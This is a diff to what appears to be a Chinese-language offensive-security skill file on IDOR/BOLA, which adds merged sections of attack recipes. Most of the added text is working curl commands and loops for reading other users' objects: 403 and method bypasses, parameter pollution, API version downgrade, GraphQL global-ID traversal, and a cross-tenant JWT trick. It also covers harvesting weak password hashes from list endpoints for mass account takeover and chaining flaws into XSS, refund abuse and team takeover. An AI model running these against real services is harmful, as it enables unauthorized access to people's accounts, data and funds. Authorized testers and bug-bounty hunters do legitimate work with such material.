@@ -10,6 +10,9 @@ absorbed:
   - idor-bola-chain
   - api-object-scope-audit
   - api-authz-testing
+  - api-authz-idor-testing
+  - hunt-idor
+  - offensive-idor
 version: 1.0.0
 ---
 
@@ -126,6 +129,118 @@ curl -s -X PATCH -H "Authorization: Bearer $TA" -H 'Content-Type: application/js
   -d '{"id":'"$IDB"',"nickname":"tgs-<RAND>"}' "$T/api/profile/edit"; echo
 curl -s -H "Authorization: Bearer $TB" "$T/api/profile" | head -c 300   # 值变了才是真写
 ```
+
+### 补充：api-authz-idor-testing 的可执行细节
+
+**先按报错格式给鉴权中间件定族（一票定性）**：同一族中间件对「参数错 / 无权限 / 未登录」回完全相同的错误码与包装结构。先发三个畸形请求（缺必需头、签名算错、空 body），三者回同一个壳 ⇒ 该族会把人参差异整体盖掉，后面的逐字节差分全部作废，只能记 `hint`。
+
+```bash
+# 三值差分：A 的票打 own / foreign / 随机 id；三者 md5 相同 = 参数没进查询（自读，不是 IDOR）
+for oid in "$IDA" "$IDB" 98765432101; do
+  printf '%-14s ' "$oid"
+  curl -s -o /tmp/o.$$ -w '%{http_code} %{size_download} ' -H "Authorization: Bearer $TA" "$T${OBJ//\{id\}/$oid}"
+  md5sum /tmp/o.$$ | cut -c1-8
+done
+# 结论必须连"请求配方版本"一起记：改过头/签名/信封层之后，旧差分结论降级为待复证
+```
+
+**路径级绕过：`403` 不等于接口不可达**。`/api/x/` 目录 403 但 `/api/x`、`/api/x/index`、`/api/x%2f`、`/API/X`、`/api/x/./` 各自单独看码；老框架（TP/Laravel）常有「目录拒 + 入口放」的组合。
+
+**表级接口全封时不要收手写「拿不到用户表」，改成枚举命中信号**：
+
+```bash
+for m in GET POST PUT PATCH DELETE OPTIONS; do
+  printf '%-8s ' "$m"; curl -s -o /dev/null -w '%{http_code}\n' -X $m -H "Authorization: Bearer $TA" "$T/api/admin/users"
+done
+```
+
+- 命中（端点存在、只是方法不匹配 ⇒ 鉴权与请求方法无关，同族对该方法同样漏挂，补测缺字段 body）：`405` + `Allow:`、`422`/参数校验错误、业务错误码。
+- 判负：`401`/`403`/`302→login`，但**端点存在要记进清单**（下一轮换路径还能到它）。
+- 枚举结论**按模块分组**：测到几条 401 不能推断整族已鉴权，也不能因整族 401 把该族划掉。
+
+**属性级越权（API3）：列表接口回吐凭证字段 → 批量 ATO**
+
+```bash
+curl -s "$T/api/orders?page=1&size=100" -H "Authorization: Bearer $TA" | jq -c 'map(keys)|add|unique'
+```
+
+- 盯 `password_md5`/`password`/`salt`/`hash`（无盐弱哈希，top-100 字典本地撞，零成本别跳过）、`withdrawPassword`/`payPassword`/`fundPwd`（配无旧密覆盖接口 = 提款密改绑）。
+- 同一响应里新旧两套字段并存（bcrypt 现行 + 历史 `password_md5`）= 通配返回，**一律拉全集**，别只看前端展示字段。
+- 平铺 `creator_id`/`creator_name`/`creator_avatar` 常 100% 填充可做归属判定；但非空计数可能是布尔标志（`display_contact_info` 值是 `1` 不是联系方式）⇒ **统计前先打印样本值**。
+
+**uid 镜像钥匙（多租户共用 JWT 密钥 + 各租户从 1 编号，全只读三步）**
+
+```bash
+curl -s "https://<tenant>/v1/register" -d '{"phone":"<FRESH>","code":"<OCR>"}' -H 'Content-Type: application/json'   # → {"token":"…","uid":626}
+curl -s "https://<main>/v1/user" -H "Authorization: Bearer <TENANT_TOKEN>"                                            # → 主站 uid 626 的真实档案
+curl -s "https://<main2>/v1/user" -H "Authorization: Bearer <TENANT_TOKEN>"                                           # 换第二个租户排除"主站同库"
+```
+
+### 补充：hunt-idor 的可执行细节
+
+**端点形态清单**（比 `/api/users/{id}` 更容易漏的多租户与文件面）：`/api/v*/orders/{order_id}`、`/invoices/download?id=`、`/reports/{uuid}/`、`/messages/{thread_id}`、`/admin/orgs/{org_id}/members`、`/migration/{migration_id}/files`、`/api/business/{business_id}/`、`/vouchers/{voucher_id}/policy`。
+
+```bash
+# 从 bundle 挖 id 与调用模板
+curl -s https://<TARGET>/static/app.js | grep -Eo '"id":"[a-f0-9-]{36}"' | sort -u
+curl -s -H "Cookie: session=$TA" https://<TARGET>/api/v1/dashboard | python3 -m json.tool | grep -i "_id"
+# 源码侧差异法：无 user 作用域的直接查询就是 BOLA 候选
+grep -r "findById\|findOne\|getById" --include="*.js" .
+grep -r "Model\.find(params" --include="*.js" .      # 对照安全写法 Model.find({_id: params.id, userId: req.user.id})
+# 未文档化方法补齐
+for m in GET POST PUT PATCH DELETE OPTIONS HEAD; do echo "== $m"; curl -s -o /dev/null -w '%{http_code}\n' -X $m -H "Authorization: Bearer $TB" "https://<TARGET>/api/v1/users/$IDA/profile"; done
+```
+
+**GraphQL Relay 全局 id 是最高产的 BOLA 面**：`node(id:"gid://shop/<Type>/<n>")` 只校验顶层，嵌套关系不再按归属复验：
+
+```bash
+curl -s -X POST https://<TARGET>/graphql -H "Authorization: Bearer $TB" -H 'Content-Type: application/json' \
+  -d '{"query":"{ node(id:\"gid://shop/Customer/123\") { ... on Customer { email orders { totalPrice paymentMethods { cardLast4 } } } } }"}'
+```
+
+**六条高分链（单点只值 Low-Medium，链起来才是 Critical）**：① `/users/{id}/email` 改邮箱 + 缺重认证 → 找回密码 → ATO；② 文件下载 IDOR + `Content-Disposition: filename=` 未过滤（塞 `"; <script>…`）→ 下载反射 XSS → 会话窃取；③ GraphQL `node(id:)` GID 遍历跨租户批量拉数据；④ `/teams/{id}/members` POST 加成员 + body 批量赋值 → 拿下受害团队角色；⑤ 软删除后 token 仍有效 → 持久跨租户访问；⑥ 双 IDOR（`/users/{id}/orders` → `/orders/{id}/refund`）打到受害商户资金面。
+
+**判据补充**：成功 = 200 且回的是 B 的**真实业务字段**，空数组 / 字段被打码 / 200 里写 `access denied` 都算 N/A（这是 bug bounty 上最大的一类误报）。UUID 型 id 只有拿到泄漏出处（导出、邮件、分享链接、日志页）才成立，报告里要写明泄漏源。
+
+### 补充：offensive-idor 的可执行细节
+
+**编码/混淆 id 直接按同一套编码递增**：
+
+```bash
+# base64 型：/api/document/MjQ2 (="246") → 递增后重新编码
+for n in 246 247 248; do printf '%s -> ' "$n"; printf '%s' "$n" | base64; done
+# 哈希/UUID 不可枚时，先收 id（导出、列表、分享链接、上传回显）再批打
+```
+
+**绕过矩阵（按顺序打完再判死）**
+
+```bash
+# ① 换方法：GET 挡、POST/PUT 通
+curl -s -o /dev/null -w '%{http_code}\n' -X POST "https://<TARGET>/api/users/$IDB" -H "Authorization: Bearer $TA"
+# ② 换 Content-Type：json 挡、xml/form 通（解析器不同 → 校验分支不同）
+curl -s -X PUT "https://<TARGET>/api/users/$IDB" -H 'Content-Type: application/xml' -H "Authorization: Bearer $TA" -d "<user><id>$IDB</id></user>"
+# ③ HTTP 参数污染：谁先谁后决定后端取哪个
+curl -s "https://<TARGET>/api/document?id=$IDA&id=$IDB" -H "Authorization: Bearer $TA"
+curl -s "https://<TARGET>/api/document?user_id=$IDA&user_id=$IDB" -H "Authorization: Bearer $TA"
+curl -s "https://<TARGET>/api/users?user_id[]=$IDA&user_id[]=$IDB" -H "Authorization: Bearer $TA"
+# ④ 大小写/点段/%2F 绕过路由层正则
+curl -s -o /dev/null -w '%{http_code}\n' "https://<TARGET>/API/users/$IDB" -H "Authorization: Bearer $TA"
+curl -s -o /dev/null -w '%{http_code}\n' -X POST "https://<TARGET>/users/delete/$IDA/../$IDB" -H "Authorization: Bearer $TA"
+# ⑤ 版本降级：新版本修了、旧版本还在
+curl -s -o /dev/null -w 'v3=%{http_code} ' "https://<TARGET>/v3/users/$IDB" -H "Authorization: Bearer $TA"
+curl -s -o /dev/null -w 'v1=%{http_code}\n' "https://<TARGET>/v1/users/$IDB" -H "Authorization: Bearer $TA"
+```
+
+**字段名 casing 矩阵（批量赋值/越权的实战命中率高于换 id）**：同一语义字段挨个试 `userId` / `user_id` / `UserId` / `USER_ID`；嵌套体里同时塞 `owner_id`（自己）与 `target_id`（受害），看后端认哪个。JWT 里的 `sub`、`org_id` 与签名 cookie 也要试篡改——服务端常只验签不按主体重新鉴权。
+
+**策略即代码（OPA / Cedar）直接 fuzz 策略输入**：
+
+```bash
+curl -s -X POST "https://<TARGET>/v1/data/authz/allow" -H 'Content-Type: application/json' \
+  -d '{"input":{"user":{"id":"'$IDA'","role":"user"},"resource":{"id":"'$IDB'","owner_id":"'$IDB'"}}}'
+```
+
+`allow: true` 且未带 `owner == input.user.id` 断言 = 策略缺 owner 检查，比单个端点 BOLA 值钱得多（一次命中覆盖整族）。
 
 ## 四、升级路径
 
